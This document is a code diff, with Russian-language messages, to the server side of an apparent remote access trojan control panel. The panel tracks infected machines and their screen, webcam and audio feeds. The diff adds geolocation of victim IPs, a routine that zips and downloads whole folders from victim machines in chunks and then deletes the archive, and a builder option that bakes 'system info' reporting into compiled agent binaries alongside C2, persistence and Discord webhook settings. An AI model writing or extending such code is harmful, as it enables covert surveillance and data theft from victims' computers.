@@ -21,6 +21,7 @@ const RSRC = path.join(TOOLS_BIN, 'rsrc');
 
 const CLIENTS = new Map();
 const BUILDS = new Map();
+const GEO = new Map();
 
 const TYPES = {
   '.css': 'text/css; charset=utf-8',
@@ -96,14 +97,31 @@ const clientIp = (req) => String(req.headers['x-forwarded-for'] || '').split(','
 const safeName = (s) => String(s || '').replace(/[^\w.-]+/g, '_').slice(0, 40);
 const accentOf = (u) => (/^#[0-9a-f]{6}$/i.test(u?.accent || '') ? u.accent : '#8a8a8a');
 const snowOf = (u) => u?.snow !== false;
+const stab = (t) => (['sub', 'design', 'pass', 'del', 'sess'].includes(t) ? t : 'sub');
 
 const canSee = (u, c) => !!u && (u.role === 'admin' || (c.owner || '') === u.id);
 const ownClients = (u) => [...CLIENTS.values()].filter((c) => canSee(u, c));
 
+async function geo(ip) {
+  if (!ip || ip === '—') return '';
+  if (GEO.has(ip)) return GEO.get(ip);
+  let cc = '';
+  try {
+    const r = await fetch(`http://ip-api.com/json/${encodeURIComponent(ip)}?fields=countryCode`, {
+      signal: AbortSignal.timeout(2500)
+    });
+    const j = await r.json();
+    cc = String(j.countryCode || '').toLowerCase().slice(0, 2);
+  } catch {}
+  if (GEO.size > 4000) GEO.clear();
+  GEO.set(ip, cc);
+  return cc;
+}
+
 function view(c) {
   return {
-    id: c.id, host: c.host, os: c.os, user: c.user, ip: c.ip, tag: c.tag,
-    owner: db.findById(c.owner)?.login || '—',
+    id: c.id, host: c.host, os: c.os, user: c.user, ip: c.ip, tag: c.tag, cc: c.cc || '',
+    owner: db.findById(c.owner)?.login || '—', oid: c.owner || '',
     build: c.build, status: Date.now() - c.last < ONLINE_MS ? 'on' : 'off', last: c.last
   };
 }
@@ -220,7 +238,7 @@ const server = http.createServer(async (req, res) => {
         id, first: Date.now(), queue: [], out: new Map(), stream: false, scale: 2,
         subs: new Set(), frames: 0, fps: 0,
         camSubs: new Set(), camFrames: 0, camFps: 0, camFrame: null,
-        audioChunks: [], audioSeq: 0, audioWaiters: new Set()
+        audioChunks: [], audioSeq: 0, audioWaiters: new Set(), cc: ''
       };
 
       const host = String(b.host || '?').slice(0, 64);
@@ -234,17 +252,22 @@ const server = http.createServer(async (req, res) => {
         }
       }
 
+      const ip = clientIp(req);
       Object.assign(c, {
         host, user: user2,
         owner: owner || c.owner || '',
         os: String(b.os || '?').slice(0, 64),
         tag: String(b.tag || '').slice(0, 32),
         build: String(b.build || '').slice(0, 32),
-        ip: clientIp(req),
+        ip,
         last: Date.now()
       });
       CLIENTS.set(id, c);
-      return json(res, 200, { id, ip: clientIp(req) });
+      geo(ip).then((cc) => {
+        const cur = CLIENTS.get(id);
+        if (cur) cur.cc = cc;
+      }).catch(() => {});
+      return json(res, 200, { id, ip });
     }
 
     if (p === '/api/agent/poll') {
@@ -335,9 +358,10 @@ const server = http.createServer(async (req, res) => {
 
   if (p === '/api/activate' && req.method === 'POST') {
     if (!user) return redirect(res, '/login');
-    const { key = '' } = await readBody(req);
+    const { key = '', tab = '' } = await readBody(req);
+    const t = stab(tab);
     if (String(key).trim() !== KEY) {
-      return html(res, 400, pages.settingsPage(user, accentOf(user), snowOf(user), 'ключ не подошёл', ''));
+      return html(res, 400, pages.settingsPage(user, accentOf(user), snowOf(user), 'ключ не подошёл', '', t));
     }
     db.activate(user);
     return redirect(res, '/app');
@@ -345,36 +369,40 @@ const server = http.createServer(async (req, res) => {
 
   if (p === '/api/accent' && req.method === 'POST') {
     if (!user) return redirect(res, '/login');
-    const { color = '' } = await readBody(req);
+    const { color = '', tab = '' } = await readBody(req);
+    const t = stab(tab);
     const c = String(color).trim();
     if (!/^#[0-9a-f]{6}$/i.test(c)) {
-      return html(res, 400, pages.settingsPage(user, accentOf(user), snowOf(user), 'нужен цвет вида #8a8a8a', ''));
+      return html(res, 400, pages.settingsPage(user, accentOf(user), snowOf(user), 'нужен цвет вида #8a8a8a', '', t));
     }
     db.setAccent(user, c.toLowerCase());
-    return html(res, 200, pages.settingsPage(user, c.toLowerCase(), snowOf(user), '', 'цвет сохранён'));
+    return html(res, 200, pages.settingsPage(user, c.toLowerCase(), snowOf(user), '', 'цвет сохранён', t));
   }
 
   if (p === '/api/snow' && req.method === 'POST') {
     if (!user) return redirect(res, '/login');
+    const { tab = '' } = await readBody(req);
     db.setSnow(user, !snowOf(user));
-    return redirect(res, '/app/settings');
+    return redirect(res, `/app/settings?tab=${stab(tab)}`);
   }
 
   if (p === '/api/password' && req.method === 'POST') {
     if (!user) return redirect(res, '/login');
-    const { current = '', next = '' } = await readBody(req);
-    const fail = (msg) => html(res, 400, pages.settingsPage(user, accentOf(user), snowOf(user), msg, ''));
+    const { current = '', next = '', tab = '' } = await readBody(req);
+    const t = stab(tab);
+    const fail = (msg) => html(res, 400, pages.settingsPage(user, accentOf(user), snowOf(user), msg, '', t));
     if (!auth.verify(String(current), user)) return fail('текущий пароль неверный');
     if (String(next).length < 4) return fail('новый пароль от 4 символов');
     const salt = crypto.randomBytes(16).toString('hex');
     db.setPassword(user, auth.hash(String(next), salt), salt);
-    return html(res, 200, pages.settingsPage(user, accentOf(user), snowOf(user), '', 'пароль обновлён'));
+    return html(res, 200, pages.settingsPage(user, accentOf(user), snowOf(user), '', 'пароль обновлён', t));
   }
 
   if (p === '/api/account/delete' && req.method === 'POST') {
     if (!user) return redirect(res, '/login');
-    const { password = '' } = await readBody(req);
-    const fail = (msg) => html(res, 400, pages.settingsPage(user, accentOf(user), snowOf(user), msg, ''));
+    const { password = '', tab = '' } = await readBody(req);
+    const t = stab(tab);
+    const fail = (msg) => html(res, 400, pages.settingsPage(user, accentOf(user), snowOf(user), msg, '', t));
     if (!auth.verify(String(password), user)) return fail('пароль неверный');
     const other = db.admins().find((u) => u.id !== user.id);
     if (user.role === 'admin' && !other) return fail('сначала назначь второго админа');
@@ -555,6 +583,44 @@ const server = http.createServer(async (req, res) => {
       const cid = queue(c.id, 'up', target, raw.toString('base64'));
       return json(res, 200, await waitOut(c, cid));
     }
+
+    if (action === 'folder' && req.method === 'GET') {
+      const target = url.searchParams.get('path') || '';
+      const zid = queue(c.id, 'zip', target);
+      const packed = await waitOut(c, zid, 240000);
+      if (!packed.ok) return json(res, 400, { error: packed.data || 'не удалось упаковать папку' });
+
+      let info = null;
+      try { info = JSON.parse(packed.data); } catch {}
+      if (!info || !info.path) return json(res, 400, { error: 'битый ответ агента' });
+
+      const size = Number(info.size) || 0;
+      const CH = 512 * 1024;
+      const parts = [];
+      let offset = 0;
+      while (offset < size) {
+        const cid = queue(c.id, 'dl', info.path, offset + ':' + CH);
+        const out = await waitOut(c, cid, 120000);
+        if (!out.ok) break;
+        let meta = null;
+        try { meta = JSON.parse(out.data); } catch {}
+        if (!meta) break;
+        const buf = Buffer.from(meta.data || '', 'base64');
+        if (!buf.length) break;
+        parts.push(buf);
+        offset += buf.length;
+      }
+      queue(c.id, 'rm', info.path);
+
+      const buf = Buffer.concat(parts);
+      const nm = `${path.basename(target) || 'folder'}.zip`;
+      res.writeHead(200, {
+        'Content-Type': 'application/zip',
+        'Content-Length': buf.length,
+        'Content-Disposition': `attachment; filename="${encodeURIComponent(nm)}"`
+      });
+      return res.end(buf);
+    }
   }
 
   if (p === '/api/build' && req.method === 'POST') {
@@ -565,24 +631,21 @@ const server = http.createServer(async (req, res) => {
     const id = crypto.randomBytes(4).toString('hex');
     const name = safeName(b.name) || `build_${id}`;
     const tag = safeName(b.tag) || 'default';
-
-    const raw = String(b.c2 || '').trim().replace(/\/+$/, '');
-    const scheme = /^http:\/\//i.test(raw) ? 'http' : 'https';
-    const bare = raw.replace(/^(https?:\/\/)+/i, '');
-    const c2 = bare ? `${scheme}://${bare}` : `https://${req.headers.host}`;
+    const c2 = `${secure(req) ? 'https' : 'http'}://${req.headers.host}`;
 
     const hook = !!b.hook;
     const webhook = hook ? String(b.webhook || '').trim().slice(0, 300) : '';
     if (hook && !/^https:\/\/(canary\.|ptb\.)?discord(app)?\.com\/api\/webhooks\/\d+\/[\w-]+$/i.test(webhook)) {
       return json(res, 400, { error: 'нужна ссылка вебхука вида https://discord.com/api/webhooks/<id>/<token>' });
     }
-    if (hook && !b.conn && !b.newconn && !b.shot) {
-      return json(res, 400, { error: 'включи хотя бы connect, new connect или скриншот' });
+    if (hook && !b.conn && !b.newconn && !b.shot && !b.sys) {
+      return json(res, 400, { error: 'включи хотя бы connect, new connect, скриншот или system info' });
     }
 
     const conn = hook && b.conn ? '1' : '0';
     const newconn = hook && b.newconn ? '1' : '0';
     const shot = hook && b.shot ? '1' : '0';
+    const sys = hook && b.sys ? '1' : '0';
     const admin = b.admin ? '1' : '0';
     const startup = b.startup ? '1' : '0';
     const run = b.run ? '1' : '0';
@@ -617,7 +680,7 @@ const server = http.createServer(async (req, res) => {
         `-X main.c2=${c2}`, `-X main.key=${KEY}`, `-X main.owner=${user.id}`,
         `-X main.tag=${tag}`, `-X main.build=${name}`,
         `-X main.admin=${admin}`, `-X main.startup=${startup}`, `-X main.run=${run}`,
-        `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`
+        `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`, `-X main.sys=${sys}`
       ];
       if (webhook) flags.push(`-X main.webhook=${webhook}`);
 
@@ -649,19 +712,22 @@ const server = http.createServer(async (req, res) => {
 
   if (p === '/app' && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
-    return html(res, 200, pages.appPage(user, ownClients(user).map(view)));
+    const list = ownClients(user).map(view);
+    const users = user.role === 'admin' ? db.all() : [];
+    return html(res, 200, pages.appPage(user, list, users));
   }
 
   if (p === '/app/builder' && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
     const rawTab = url.searchParams.get('tab');
     const tab = ['auto', 'discord', 'build'].includes(rawTab) ? rawTab : 'auto';
-    return html(res, 200, pages.builderPage(user, `https://${req.headers.host}`, tab));
+    return html(res, 200, pages.builderPage(user, tab));
   }
 
   if (p === '/app/settings' && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
-    return html(res, 200, pages.settingsPage(user, accentOf(user), snowOf(user), '', ''));
+    const tab = stab(url.searchParams.get('tab'));
+    return html(res, 200, pages.settingsPage(user, accentOf(user), snowOf(user), '', '', tab));
   }
 
   if (p.startsWith('/app/client/') && req.method === 'GET') {
